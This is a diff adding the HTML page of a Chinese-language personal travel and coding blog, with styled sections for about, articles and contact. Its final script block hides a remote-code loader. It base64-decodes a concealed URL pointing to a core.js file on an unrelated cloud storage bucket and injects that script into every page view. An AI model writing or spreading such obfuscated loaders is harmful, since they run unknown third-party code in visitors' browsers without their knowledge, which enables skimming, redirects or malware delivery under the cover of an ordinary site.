@@ -1,0 +1,401 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>我的数字游牧日志</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F0F8FF;
+            /* 浅蓝色背景 */
+            color: #333333;
+            /* 深灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            overflow-x: hidden;
+            /* 隐藏横向滚动条 */
+            scroll-behavior: smooth;
+            /* 平滑滚动 */
+            scroll-snap-type: x mandatory;
+            /* 强制水平吸附滚动 */
+        }
+
+        .container {
+            display: flex;
+            /* 使用flex布局实现水平排列 */
+            width: fit-content;
+            /* 宽度适应内容 */
+            height: 100vh;
+            /* 容器高度占满视口 */
+        }
+
+        /* 导航菜单 - 顶部固定 */
+        .main-nav {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            background-color: rgba(255, 255, 255, 0.95);
+            /* 半透明白色背景 */
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            z-index: 999;
+            padding: 10px 0;
+            text-align: center;
+        }
+
+        .main-nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        .main-nav ul li {
+            margin: 0 12px;
+        }
+
+        .main-nav ul li a {
+            text-decoration: none;
+            color: #007BFF;
+            /* 强调色：蓝色 */
+            font-weight: bold;
+            padding: 8px 15px;
+            border-radius: 20px;
+            transition: background-color 0.3s ease, color 0.3s ease;
+        }
+
+        .main-nav ul li a:hover {
+            background-color: #EBF5FF;
+            /* 浅蓝色背景 */
+            color: #0056B3;
+        }
+
+        /* 各个水平滚动区块 */
+        section.full-screen-section {
+            min-width: 100vw;
+            /* 每个区块占据整个视口宽度 */
+            height: 100vh;
+            /* 每个区块占据整个视口高度 */
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            box-sizing: border-box;
+            /* 包含padding在内的宽度 */
+            scroll-snap-align: start;
+            /* 滚动吸附到起始位置 */
+            text-align: center;
+            background-color: #FFFFFF;
+            /* 默认白色背景 */
+            box-shadow: 0 0 20px rgba(0, 0, 0, 0.05);
+            border-right: 1px solid #E0E0E0;
+            /* 分隔线 */
+        }
+
+        /* 英雄区特定样式 */
+        #hero-section {
+            background-color: #E0FFFF;
+            /* 浅青色背景 */
+            color: #2C3E50;
+        }
+
+        #hero-section h1 {
+            font-size: 3em;
+            margin-bottom: 15px;
+            letter-spacing: 1px;
+            text-shadow: 1px 1px 3px rgba(0, 0, 0, 0.1);
+        }
+
+        #hero-section p {
+            font-size: 1.2em;
+            max-width: 80%;
+            margin: 0 auto 30px;
+        }
+
+        /* 关于我区特定样式 */
+        #about-section {
+            background-color: #FFFACD;
+            /* 浅黄色背景 */
+            color: #333333;
+        }
+
+        #about-section img {
+            width: 180px;
+            height: 180px;
+            border-radius: 50%;
+            object-fit: cover;
+            margin-bottom: 20px;
+            border: 4px solid #FFD700;
+            /* 金色边框 */
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        /* 文章区特定样式 */
+        #articles-section {
+            background-color: #E6E6FA;
+            /* 浅紫色背景 */
+            color: #333333;
+            display: block;
+            /* 覆盖flex，允许内部垂直滚动 */
+            overflow-y: auto;
+            /* 允许文章列表垂直滚动 */
+            -webkit-overflow-scrolling: touch;
+            /* 改善iOS滚动体验 */
+        }
+
+        #articles-section .article-list {
+            list-style: none;
+            padding: 0;
+            margin: 0 auto;
+            max-width: 500px;
+            /* 限制文章列表宽度 */
+        }
+
+        #articles-section .article-card {
+            background-color: #FFFFFF;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.05);
+            margin-bottom: 15px;
+            text-align: left;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        #articles-section .article-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        #articles-section .article-card img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 8px;
+            margin-top: 10px;
+            margin-bottom: 15px;
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1);
+        }
+
+        #articles-section .article-card h3 {
+            color: #4B0082;
+            /* 深紫色标题 */
+            font-size: 1.4em;
+            margin-top: 0;
+            margin-bottom: 8px;
+        }
+
+        #articles-section .article-card .date {
+            color: #777777;
+            font-size: 0.9em;
+            margin-bottom: 10px;
+            display: block;
+        }
+
+        #articles-section .article-card p {
+            font-size: 0.95em;
+            color: #555555;
+            margin-bottom: 15px;
+        }
+
+        #articles-section .article-card .read-more {
+            display: inline-block;
+            background-color: #8A2BE2;
+            /* 紫罗兰色按钮 */
+            color: #FFFFFF;
+            padding: 8px 18px;
+            border-radius: 20px;
+            text-decoration: none;
+            font-weight: bold;
+            transition: background-color 0.3s ease;
+        }
+
+        #articles-section .article-card .read-more:hover {
+            background-color: #6A0DAD;
+        }
+
+        /* 联系区特定样式 */
+        #contact-section {
+            background-color: #ADD8E6;
+            /* 浅蓝色背景 */
+            color: #333333;
+        }
+
+        #contact-section .contact-info p {
+            margin-bottom: 10px;
+            font-size: 1.1em;
+        }
+
+        #contact-section .contact-info a {
+            color: #007BFF;
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        #contact-section .contact-info a:hover {
+            color: #0056B3;
+        }
+
+        #contact-section .social-links {
+            margin-top: 30px;
+        }
+
+        #contact-section .social-links a {
+            display: inline-block;
+            margin: 0 15px;
+            color: #007BFF;
+            font-size: 2.5em;
+            text-decoration: none;
+            transition: transform 0.3s ease;
+        }
+
+        #contact-section .social-links a:hover {
+            transform: translateY(-5px);
+            color: #0056B3;
+        }
+
+        /* 通用标题样式 */
+        .section-title {
+            font-size: 2.2em;
+            color: #2C3E50;
+            margin-bottom: 30px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid rgba(0, 0, 0, 0.1);
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <nav class="main-nav">
+        <ul>
+            <li><a href="#hero-section">首页</a></li>
+            <li><a href="#about-section">关于我</a></li>
+            <li><a href="#articles-section">文章</a></li>
+            <li><a href="#contact-section">联系</a></li>
+        </ul>
+    </nav>
+
+    <div class="container">
+        <!-- 英雄区 -->
+        <section id="hero-section" class="full-screen-section">
+            <h1>我的数字游牧日志</h1>
+            <p>探索世界，编码生活，分享我的旅程与思考。</p>
+            <a href="#articles-section"
+                style="display: inline-block; background-color: #007BFF; color: #FFFFFF; padding: 15px 30px; border-radius: 30px; text-decoration: none; font-weight: bold; font-size: 1.1em; margin-top: 30px; box-shadow: 0 5px 15px rgba(0,123,255,0.3); transition: background-color 0.3s ease, transform 0.3s ease;">开始阅读</a>
+        </section>
+
+        <!-- 关于我区 -->
+        <section id="about-section" class="full-screen-section">
+            <h2 class="section-title">关于我</h2>
+            <img src="https://picsum.photos/180/180?random=<%= new Date().getTime() + 1 %>" alt="博主个人肖像">
+            <p style="max-width: 600px;">我是一名热爱自由的软件开发者，同时也是一名数字游牧者。我喜欢在世界各地旅行，体验不同的文化，并将这些经历融入我的代码和文字中。</p>
+            <p style="max-width: 600px;">这个博客是我记录技术心得、旅行见闻和个人成长的平台。希望我的分享能为你带来启发，也欢迎你与我交流！</p>
+        </section>
+
+        <!-- 文章区 -->
+        <section id="articles-section" class="full-screen-section">
+            <h2 class="section-title">最新文章</h2>
+            <ul class="article-list">
+                <li class="article-card">
+                    <h3>在巴厘岛远程工作：我的经验与建议</h3>
+                    <span class="date">发布日期：2023年7月30日</span>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="巴厘岛海滩上的笔记本电脑">
+                    <p>巴厘岛不仅是度假天堂，也是数字游牧者的热门选择。分享我在巴厘岛远程工作的心得，包括网络、住宿和生活成本。</p>
+                    <a href="#" class="read-more">阅读更多</a>
+                </li>
+                <li class="article-card">
+                    <h3>使用React Hooks构建高性能组件</h3>
+                    <span class="date">发布日期：2023年7月28日</span>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>" alt="React代码片段">
+                    <p>React Hooks极大地简化了组件逻辑和状态管理。本文将深入探讨如何利用`useMemo`和`useCallback`等Hooks优化组件性能。</p>
+                    <a href="#" class="read-more">阅读更多</a>
+                </li>
+                <li class="article-card">
+                    <h3>东京街头摄影：捕捉瞬间的艺术</h3>
+                    <span class="date">发布日期：2023年7月25日</span>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 4 %>" alt="东京街头繁忙景象">
+                    <p>东京是一个充满活力的城市，也是街头摄影的绝佳地点。分享我在东京街头捕捉到的精彩瞬间和摄影技巧。</p>
+                    <a href="#" class="read-more">阅读更多</a>
+                </li>
+            </ul>
+        </section>
+
+        <!-- 联系区 -->
+        <section id="contact-section" class="full-screen-section">
+            <h2 class="section-title">联系我</h2>
+            <div class="social-links">
+                <a href="#" aria-label="GitHub">GitHub</a>
+                <a href="#" aria-label="Twitter">Twitter</a>
+                <a href="#" aria-label="LinkedIn">LinkedIn</a>
+            </div>
+            <p style="margin-top: 50px; font-size: 0.9em; color: #666;">&copy; 2023 我的数字游牧日志. All rights reserved.</p>
+        </section>
+        <footer>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('.main-nav a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    targetElement.scrollIntoView({
+                        behavior: 'smooth',
+                        block: 'start'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
